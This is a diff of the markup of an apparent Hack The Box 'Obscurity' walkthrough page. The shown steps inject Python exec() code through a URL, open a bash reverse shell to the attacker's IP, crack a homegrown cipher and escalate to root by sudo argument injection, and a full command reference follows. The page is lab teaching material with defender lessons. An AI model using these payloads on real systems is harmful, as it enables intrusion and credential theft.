 <h2 id="step-5-exploiting-python-exec-injection">Step 5: Exploiting Python exec() Injection</h2>
 <h3 id="proof-of-concept-ping">Proof of Concept (Ping)</h3>
 <p><strong>Terminal 1 (Listener):</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 11"><code class="language-bash" data-language="bash">sudo tcpdump -i tun0 icmp
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 11"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo tcpdump -i tun0 icmp
 </code></pre>
 <p><strong>Terminal 2 (Attack):</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 12"><code class="language-bash" data-language="bash">curl "http://10.129.227.178:8080/';os.system('ping%20-c%201%2010.10.16.84');'"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 12"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl "http://10.129.227.178:8080/';os.system('ping%20-c%201%2010.10.16.84');'"
 </code></pre>
 <h3 id="why-we-test-with-ping-first">Why We Test with Ping First</h3>
 <p>Before we try to get a full shell, we use a <strong>blind command execution test</strong>. Why?</p>
@@ -197,29 +198,29 @@ cat SuperSecureServer.py
 <ol>
 <li><strong>HTTP Request:</strong> <code>GET /';os.system('ping%20-c%201%2010.10.16.84');' HTTP/1.1</code></li>
 <li><strong>Request.doc:</strong> <code>';os.system('ping%20-c%201%2010.10.16.84');'</code></li>
-<li><strong>URL Decode:</strong> <code>';os.system('ping -c 1 10.10.16.84');'</code></li>
-<li><strong>String Format:</strong> <code>output = 'Document: ';os.system('ping -c 1 10.10.16.84');''</code></li>
-<li><strong>Exec() runs it.</strong> The middle statement executes <code>ping -c 1 10.10.16.84</code>.</li>
+<li><strong>URL Decode:</strong> <code>';os.system('ping <span class="whole-word">-c</span> 1 10.10.16.84');'</code></li>
+<li><strong>String Format:</strong> <code>output = 'Document: ';os.system('ping <span class="whole-word">-c</span> 1 10.10.16.84');''</code></li>
+<li><strong>exec() runs it.</strong> The middle statement executes <code>ping <span class="whole-word">-c</span> 1 10.10.16.84</code>.</li>
 </ol>
 
 <p>We're being methodical: <em>"Don't rush to a reverse shell. Confirm the primitive first. If the ping works, the shell will work. If the ping fails, I need to debug my payload syntax before I waste time on a listener."</em></p>
 <h3 id="getting-the-reverse-shell">Getting the Reverse Shell</h3>
 <p><strong>Terminal 1 (Listener):</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 13"><code class="language-bash" data-language="bash">nc -lvnp 443
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 13"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nc -lvnp 443
 </code></pre>
 <p><strong>Terminal 2 (Attack):</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 14"><code class="language-bash" data-language="bash">curl "http://10.129.227.178:8080/';os.system('bash%20-c%20%22bash%20-i%20%3E&amp;%20/dev/tcp/10.10.16.84/443%200%3E&amp;1%22');'"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 14"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl "http://10.129.227.178:8080/';os.system('bash%20-c%20%22bash%20-i%20%3E&amp;%20/dev/tcp/10.10.16.84/443%200%3E&amp;1%22');'"
 </code></pre>
 <h3 id="why-this-payload">Why This Payload?</h3>
 <p>We're using a <strong>bash reverse shell one-liner</strong>:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 15"><code class="language-bash" data-language="bash">bash -c "bash -i &gt;&amp; /dev/tcp/10.10.16.84/443 0&gt;&amp;1"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 15"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">bash -c "bash -i &gt;&amp; /dev/tcp/10.10.16.84/443 0&gt;&amp;1"
 </code></pre>
 <p>This creates an interactive bash session that redirects:</p>
 <ul>
-<li><code>stdout</code> and <code>stderr</code> (<code>&gt;&amp;</code>) to a TCP connection to our Kali machine</li>
-<li><code>stdin</code> (<code>0&gt;&amp;1</code>) from that same connection</li>
+<li><code class="article-code-short">stdout</code> and <code class="article-code-short">stderr</code> (<code class="article-code-short">&gt;&amp;</code>) to a TCP connection to our Kali machine</li>
+<li><code class="article-code-short">stdin</code> (<code class="article-code-short">0&gt;&amp;1</code>) from that same connection</li>
 </ul>
-<p>We wrap it in <code>bash -c</code> because the <code>os.system()</code> call needs a single command string. We URL-encode spaces and special characters so the HTTP request is valid.</p>
+<p>We wrap it in <code class="article-code-short">bash -c</code> because the <code>os.system()</code> call needs a single command string. We URL-encode spaces and special characters so the HTTP request is valid.</p>
 
 <blockquote>
 <p><strong>Verify your exploit primitive with a safe test (ping/dns) before deploying a reverse shell.</strong> This saves time debugging whether your shell failed because of networking issues, firewall rules, or bad payload syntax.</p>
@@ -227,7 +228,7 @@ cat SuperSecureServer.py
 <hr>
 <h2 id="step-6-stabilizing-the-shell">Step 6: Stabilizing the Shell</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 16"><code class="language-bash" data-language="bash">python3 -c 'import pty; pty.spawn("/bin/bash")'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 16"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 -c 'import pty; pty.spawn("/bin/bash")'
 # Press Ctrl+Z
 stty raw -echo; fg
 reset
@@ -238,11 +239,11 @@ reset
 <li>No command history (arrow keys don't work)</li>
 <li>No tab completion</li>
 <li>No clear command</li>
-<li><code>Ctrl+C</code> kills the shell instead of cancelling a command</li>
-<li>Some commands (like <code>sudo</code>, <code>vim</code>, <code>ssh</code>) require a TTY (terminal device)</li>
+<li><code class="article-code-short">Ctrl+C</code> kills the shell instead of cancelling a command</li>
+<li>Some commands (like <code class="article-code-short">sudo</code>, <code class="article-code-short">vim</code>, <code class="article-code-short">ssh</code>) require a TTY (terminal device)</li>
 </ul>
 <h3 id="what-pty-does">What PTY Does</h3>
-<p>PTY stands for <strong>Pseudo-Terminal</strong>. It makes our shell behave like a real terminal session. The <code>stty raw -echo</code> command on our Kali machine tells our local terminal to pass keystrokes directly to the remote shell without interpreting them locally.</p>
+<p>PTY stands for <strong>Pseudo-Terminal</strong>. It makes our shell behave like a real terminal session. The <code>stty raw <span class="whole-word">-echo</span></code> command on our Kali machine tells our local terminal to pass keystrokes directly to the remote shell without interpreting them locally.</p>
 
 <p>We're thinking: <em>"I have a shell, but it's fragile. Before I start exploring and running complex commands, I need a stable environment. A broken shell during privilege escalation could mean losing access and having to start over."</em></p>
 
@@ -252,14 +253,14 @@ reset
 <hr>
 <h2 id="step-7-post-exploitation-enumeration">Step 7: Post-Exploitation Enumeration</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 17"><code class="language-bash" data-language="bash">cd /home/robert &amp;&amp; ls -la
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 17"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cd /home/robert &amp;&amp; ls -la
 cat check.txt
 cat out.txt
 cat passwordreminder.txt
 python3 SuperSecureCrypt.py -h
 </code></pre>
 
-<p>Now that we have a stable shell as <code>www-data</code>, we need to <strong>escalate privileges</strong>. The first place to look is always <code>/home</code> -- user home directories often contain:</p>
+<p>Now that we have a stable shell as <code class="article-code-short">www-data</code>, we need to <strong>escalate privileges</strong>. The first place to look is always <code class="article-code-short">/home</code> -- user home directories often contain:</p>
 <ul>
 <li>SSH keys</li>
 <li>Passwords or password hints</li>
@@ -267,14 +268,14 @@ python3 SuperSecureCrypt.py -h
 <li>Scripts or applications with vulnerabilities</li>
 </ul>
 <h3 id="what-we-found-3">What We Found</h3>
-<pre tabindex="0" aria-label="Code or terminal block 18"><code>check.txt            - plaintext message
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 18"><span class="article-code-toolbar" data-language="text"></span><code>check.txt            - plaintext message
 out.txt              - encrypted output
 passwordreminder.txt - encrypted password reminder
 SuperSecureCrypt.py  - the encryption program
 user.txt             - the user flag (unreadable by www-data)
 </code></pre>
 
-<p>We're seeing a pattern: the box gives us both the <strong>encryption tool</strong> and a <strong>known plaintext/ciphertext pair</strong>. This is a strong hint. The developer left <code>check.txt</code> (plaintext) and <code>out.txt</code> (ciphertext) as a way to verify the encryption key works. For an attacker, this is a gift.</p>
+<p>We're seeing a pattern: the box gives us both the <strong>encryption tool</strong> and a <strong>known plaintext/ciphertext pair</strong>. This is a strong hint. The developer left <code>check.txt</code> (plaintext) and <code class="article-code-short">out.txt</code> (ciphertext) as a way to verify the encryption key works. For an attacker, this is a gift.</p>
 <p>We're thinking: <em>"If I can figure out how this encryption works, I can use the known plaintext to recover the key. Then I can decrypt the password reminder and get robert's password."</em></p>
 
 <blockquote>
@@ -284,7 +285,7 @@ user.txt             - the user flag (unreadable by www-data)
 <h2 id="step-8-cryptographic-analysis-known-plaintext-attack">Step 8: Cryptographic Analysis (Known-Plaintext Attack)</h2>
 <h3 id="understanding-the-encryption">Understanding the Encryption</h3>
 <p>Looking at <code>SuperSecureCrypt.py</code>:</p>
-<pre tabindex="0" aria-label="python code or terminal block 19"><code class="language-python" data-language="python">def encrypt(text, key):
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 19"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">def encrypt(text, key):
     keylen = len(key)
     keyPos = 0
     encrypted = ""
@@ -324,26 +325,26 @@ def decrypt(text, key):
 <li>They have been analyzed by cryptographers for decades</li>
 </ol>
 <p>This custom algorithm is just <strong>repeated addition</strong>. If you know any plaintext and its ciphertext, you can solve for the key:</p>
-<pre tabindex="0" aria-label="Code or terminal block 20"><code>key_char = (cipher_char - plain_char) % 255
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 20"><span class="article-code-toolbar" data-language="text"></span><code>key_char = (cipher_char - plain_char) % 255
 </code></pre>
 <h3 id="the-attack-using-the-script-against-itself">The Attack: Using the Script Against Itself</h3>
 <p>We have:</p>
 <ul>
 <li><code>check.txt</code> = plaintext</li>
-<li><code>out.txt</code> = ciphertext of check.txt</li>
+<li><code class="article-code-short">out.txt</code> = ciphertext of check.txt</li>
 </ul>
-<p>If we "decrypt" <code>out.txt</code> using <code>check.txt</code> as the "key," the math works out to:</p>
-<pre tabindex="0" aria-label="Code or terminal block 21"><code>result = (cipher_char - plain_char) % 255 = key_char
+<p>If we "decrypt" <code class="article-code-short">out.txt</code> using <code>check.txt</code> as the "key," the math works out to:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 21"><span class="article-code-toolbar" data-language="text"></span><code>result = (cipher_char - plain_char) % 255 = key_char
 </code></pre>
 <p>So we run:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 22"><code class="language-bash" data-language="bash">python3 SuperSecureCrypt.py -i out.txt -k "$(cat check.txt)" -d -o /tmp/key.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 22"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 SuperSecureCrypt.py -i out.txt -k "$(cat check.txt)" -d -o /tmp/key.txt
 cat /tmp/key.txt
 </code></pre>
 <p><strong>Output:</strong> <code>alexandrovichalexandrovichalexandrovich...</code></p>
 <p>The key is <strong><code>alexandrovich</code></strong>.</p>
 <h3 id="decrypting-the-password">Decrypting the Password</h3>
 <p>Now that we have the key:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 23"><code class="language-bash" data-language="bash">python3 SuperSecureCrypt.py -i passwordreminder.txt -k alexandrovich -d -o /tmp/passwd.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 23"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 SuperSecureCrypt.py -i passwordreminder.txt -k alexandrovich -d -o /tmp/passwd.txt
 cat /tmp/passwd.txt
 </code></pre>
 <p><strong>Output:</strong> <code>SecThruObsFTW</code></p>
@@ -356,12 +357,12 @@ cat /tmp/passwd.txt
 <hr>
 <h2 id="step-9-privilege-escalation-to-robert">Step 9: Privilege Escalation to robert</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 24"><code class="language-bash" data-language="bash">su robert
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 24"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">su robert
 # Password: REDACTED
 cat /home/robert/user.txt
 </code></pre>
 
-<p>Now that we have robert's password, we can authenticate as him. We use <code>su</code> (switch user) instead of SSH because we already have a shell on the box -- no need to make a new network connection.</p>
+<p>Now that we have robert's password, we can authenticate as him. We use <code class="article-code-short">su</code> (switch user) instead of SSH because we already have a shell on the box -- no need to make a new network connection.</p>
 <h3 id="what-we-found-4">What We Found</h3>
 <p><strong>User flag:</strong> <code>7603f0f[redacted]35349696</code></p>
 
@@ -369,14 +370,14 @@ cat /home/robert/user.txt
 <hr>
 <h2 id="step-10-root-privilege-escalation">Step 10: Root Privilege Escalation</h2>
 <h3 id="checking-sudo-privileges">Checking sudo Privileges</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 25"><code class="language-bash" data-language="bash">sudo -l
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 25"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo -l
 </code></pre>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 26"><code>User robert may run the following commands on obscure:
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 26"><span class="article-code-toolbar" data-language="text"></span><code>User robert may run the following commands on obscure:
     (ALL) NOPASSWD: /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 </code></pre>
 <h3 id="why-this-is-interesting">Why This Is Interesting</h3>
-<p><code>sudo -l</code> tells us what commands robert can run as root without a password. The only entry is a <strong>custom Python script</strong> -- another instance of custom software. Custom software running with elevated privileges is a <strong>privilege escalation useful sources</strong>.</p>
+<p><code class="article-code-short">sudo -l</code> tells us what commands robert can run as root without a password. The only entry is a <strong>custom Python script</strong> -- another instance of custom software. Custom software running with elevated privileges is a common route for <strong>privilege escalation</strong>.</p>
 <h3 id="analyzing-betterssh-py">Analyzing BetterSSH.py</h3>
 <p>The script:</p>
 <ol>
@@ -384,31 +385,31 @@ cat /home/robert/user.txt
 <li>Copies <code>/etc/shadow</code> to <code>/tmp/SSH/[random_name]</code></li>
 <li>Sleeps for 0.1 seconds</li>
 <li>Validates the password against the shadow hash</li>
-<li>If authenticated, enters a loop that runs commands via <code>sudo -u [user]</code></li>
+<li>If authenticated, enters a loop that runs commands via <code>sudo <span class="whole-word">-u</span> [user]</code></li>
 </ol>
 <p>The critical code is:</p>
-<pre tabindex="0" aria-label="python code or terminal block 27"><code class="language-python" data-language="python">command = input(session['user'] + "@Obscure$ ")
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 27"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">command = input(session['user'] + "@Obscure$ ")
 cmd = ['sudo', '-u',  session['user']]
 cmd.extend(command.split(" "))
 proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
 </code></pre>
 <h3 id="finding-the-vulnerability">Finding the Vulnerability</h3>
 <p>The script builds the command list as:</p>
-<pre tabindex="0" aria-label="python code or terminal block 28"><code class="language-python" data-language="python">cmd = ['sudo', '-u', 'robert']
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 28"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">cmd = ['sudo', '-u', 'robert']
 # Then extends with our input
 cmd = ['sudo', '-u', 'robert', '-u', 'root', 'cat', '/root/root.txt']
 </code></pre>
-<p><strong>How <code>sudo</code> handles multiple <code>-u</code> flags:</strong> When <code>sudo</code> receives multiple <code>-u</code> options, the <strong>last one wins</strong>. This is standard behavior for many command-line tools.</p>
-<p>So <code>sudo -u robert -u root cat /root/root.txt</code> executes as <strong>root</strong>.</p>
+<p><strong>How <code class="article-code-short">sudo</code> handles multiple <code class="article-code-short">-u</code> flags:</strong> When <code class="article-code-short">sudo</code> receives multiple <code class="article-code-short">-u</code> options, the <strong>last one wins</strong>. This is standard behavior for many command-line tools.</p>
+<p>So <code>sudo <span class="whole-word">-u</span> robert <span class="whole-word">-u</span> root cat /root/root.txt</code> executes as <strong>root</strong>.</p>
 
 <p>We're analyzing the script as if we wrote it. We ask:</p>
 <ul>
 <li><em>"What assumptions did the developer make?"</em> They assumed the user would only enter simple commands.</li>
-<li><em>"What can I inject?"</em> The <code>command.split(" ")</code> splits on spaces, but <code>sudo</code> parses arguments sequentially. Adding <code>-u root</code> before our real command hijacks the privilege level.</li>
+<li><em>"What can I inject?"</em> The <code>command.split(" ")</code> splits on spaces, but <code class="article-code-short">sudo</code> parses arguments sequentially. Adding <code class="article-code-short">-u root</code> before our real command hijacks the privilege level.</li>
 <li><em>"Why does this work?"</em> Because the developer trusted user input to be a simple command, not a command with its own flags.</li>
 </ul>
 <h3 id="exploitation">Exploitation</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 29"><code class="language-bash" data-language="bash">mkdir -p /tmp/SSH
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 29"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">mkdir -p /tmp/SSH
 sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 # Enter username: robert
 # Enter password: REDACTED
@@ -417,12 +418,12 @@ sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 </code></pre>
 <p><strong>Root flag:</strong> <code>ea0cac[redacted]695d4b6d</code></p>
 <h3 id="why-we-created-tmp-ssh-first">Why We Created /tmp/SSH First</h3>
-<p>The script writes the shadow file to <code>/tmp/SSH/[random]</code>. If <code>/tmp/SSH</code> doesn't exist, the script crashes with a <code>FileNotFoundError</code>. This is a small detail that could block exploitation if we didn't know about it.</p>
+<p>The script writes the shadow file to <code>/tmp/SSH/[random]</code>. If <code class="article-code-short">/tmp/SSH</code> doesn't exist, the script crashes with a <code>FileNotFoundError</code>. This is a small detail that could block exploitation if we didn't know about it.</p>
 
 <blockquote>
 <p><strong>When analyzing sudo privileges, always read the source code of custom scripts.</strong> Look for:</p>
 <ul>
-<li><code>subprocess.Popen</code>, <code>os.system</code>, or <code>exec</code> with user input</li>
+<li><code>subprocess.Popen</code>, <code>os.system</code>, or <code class="article-code-short">exec</code> with user input</li>
 <li>Command-line argument injection opportunities</li>
 <li>Race conditions (file operations with predictable paths or timing windows)</li>
 <li>Path hijacking (directories in PATH that are writable by the user)</li>
@@ -436,7 +437,7 @@ sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 <li>Run a loop constantly reading <code>/tmp/SSH/*</code></li>
 <li>Run BetterSSH simultaneously</li>
 <li>Catch the shadow file before it's deleted</li>
-<li>Crack the root password hash with <code>john</code> or <code>hashcat</code></li>
+<li>Crack the root password hash with <code class="article-code-short">john</code> or <code class="article-code-short">hashcat</code></li>
 </ol>
 <p><strong>Mechanism:</strong> The developer assumed 0.1 seconds was "too fast" to exploit. On a modern CPU, 0.1 seconds is an eternity.</p>
 <h3 id="path-2-directory-replacement">Path 2: Directory Replacement</h3>
@@ -447,13 +448,13 @@ sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 <li>Write a malicious <code>BetterSSH.py</code> that spawns a root shell</li>
 <li>Run <code>sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py</code></li>
 </ol>
-<p><strong>Mechanism:</strong> <code>sudo</code> checks the path, not the file contents. If you can replace the directory or file, you control what runs as root.</p>
+<p><strong>Mechanism:</strong> <code class="article-code-short">sudo</code> checks the path, not the file contents. If you can replace the directory or file, you control what runs as root.</p>
 <p><strong>Note:</strong> In our instance, this was patched -- the <code>BetterSSH</code> directory was owned by root and not writable by robert.</p>
 <h3 id="path-3-python-path-hijacking-patched">Path 3: Python Path Hijacking (Patched)</h3>
 <p>Python loads modules from the script's directory first. If <code>BetterSSH/</code> was writable, robert could create a fake <code>subprocess.py</code> in that directory. When BetterSSH imported <code>subprocess</code>, it would load robert's malicious version instead of the system library.</p>
 <p><strong>Mechanism:</strong> Python's module resolution prioritizes the local directory. This is well-known behavior that many developers forget about.</p>
 <h3 id="path-4-lxd-group-patched">Path 4: LXD Group (Patched)</h3>
-<p>At release, robert was in the <code>lxd</code> group. Members of the <code>lxd</code> group can create privileged containers that mount the host filesystem. An attacker could:</p>
+<p>At release, robert was in the <code class="article-code-short">lxd</code> group. Members of the <code class="article-code-short">lxd</code> group can create privileged containers that mount the host filesystem. An attacker could:</p>
 <ol>
 <li>Import an Alpine Linux container image</li>
 <li>Create a privileged container with the host root mounted as <code>/mnt/root</code></li>
@@ -464,15 +465,15 @@ sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 <h2 id="lessons-learned">Lessons Learned</h2>
 <h3 id="for-attackers">For Attackers</h3>
 <ol>
-<li><strong>Custom software is fertile ground for vulnerabilities.</strong> prioritize custom applications over standard, well-tested services.</li>
+<li><strong>Custom software is fertile ground for vulnerabilities.</strong> Prioritize custom applications over standard, well-tested services.</li>
 <li><strong>Source code access changes everything.</strong> A single source file leak can turn a black-box test into a code audit.</li>
 <li><strong>Do not underestimate implementation shortcuts.</strong> "Secret" directories, hardcoded credentials, debug comments, and test files are everywhere.</li>
 <li><strong>Custom cryptography is a vulnerability, not a feature.</strong> If you see homegrown encryption, look for known-plaintext attacks.</li>
-<li><strong>Sudo on custom scripts is dangerous.</strong> analyze what the script does and how it handles user input.</li>
+<li><strong>Sudo on custom scripts is dangerous.</strong> Analyze what the script does and how it handles user input.</li>
 </ol>
 <h3 id="for-defenders">For Defenders</h3>
 <ol>
-<li><strong>Do not use <code>exec()</code> or <code>eval()</code> with user input.</strong> There is no safe way to do this.</li>
+<li><strong>Do not use <code class="article-code-short">exec()</code> or <code class="article-code-short">eval()</code> with user input.</strong> There is no safe way to do this.</li>
 <li><strong>Don't rely on obscurity.</strong> Hiding your source code or using custom algorithms doesn't make you secure.</li>
 <li><strong>Remove debug code and comments before deployment.</strong> That "note to devs" gave away the entire attack path.</li>
 <li><strong>Use standard cryptography.</strong> AES, RSA, and ChaCha20 exist for a reason.</li>
@@ -481,7 +482,7 @@ sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 </ol>
 <hr>
 <h2 id="complete-command-reference">Complete Command Reference</h2>
-<pre tabindex="0" aria-label="bash code or terminal block 30"><code class="language-bash" data-language="bash"># Step 1: Recon
+<pre class="article-code-long" data-code-bar role="group" tabindex="0" aria-label="bash code, block 30"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Step 1: Recon
 nmap -p- --min-rate 10000 10.129.227.178
 nmap -p 22,8080 -sC -sV 10.129.227.178
 
@@ -525,21 +526,21 @@ sudo /usr/bin/python3 /home/robert/BetterSSH/BetterSSH.py
 # password: REDACTED
 # -u root cat /root/root.txt
 </code></pre>
-<hr>13:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L29",null,{"headings":[{"id":"background","label":"Background"},{"id":"step-1-initial-reconnaissance-nmap","label":"Step 1: Initial Reconnaissance (Nmap)"},{"id":"step-2-web-enumeration","label":"Step 2: Web Enumeration"},{"id":"step-3-discovering-the-secret-directory","label":"Step 3: Discovering the Secret Directory"},{"id":"step-4-source-code-analysis","label":"Step 4: Source Code Analysis"},{"id":"step-5-exploiting-python-exec-injection","label":"Step 5: Exploiting Python exec() Injection"},{"id":"step-6-stabilizing-the-shell","label":"Step 6: Stabilizing the Shell"},{"id":"step-7-post-exploitation-enumeration","label":"Step 7: Post-Exploitation Enumeration"},{"id":"step-8-cryptographic-analysis-known-plaintext-attack","label":"Step 8: Cryptographic Analysis (Known-Plaintext Attack)"},{"id":"step-9-privilege-escalation-to-robert","label":"Step 9: Privilege Escalation to robert"},{"id":"step-10-root-privilege-escalation","label":"Step 10: Root Privilege Escalation"},{"id":"alternative-root-paths","label":"Alternative Root Paths"},{"id":"lessons-learned","label":"Lessons Learned"},{"id":"complete-command-reference","label":"Complete Command Reference"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/6c5a33d5515bef07ca9ed3c33aefb71993b86d63/HTB-Obscurity.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit 6c5a33d5515b",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"3 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2a"}}]]}]
-14:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-15:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$Ld","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$Ld","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new 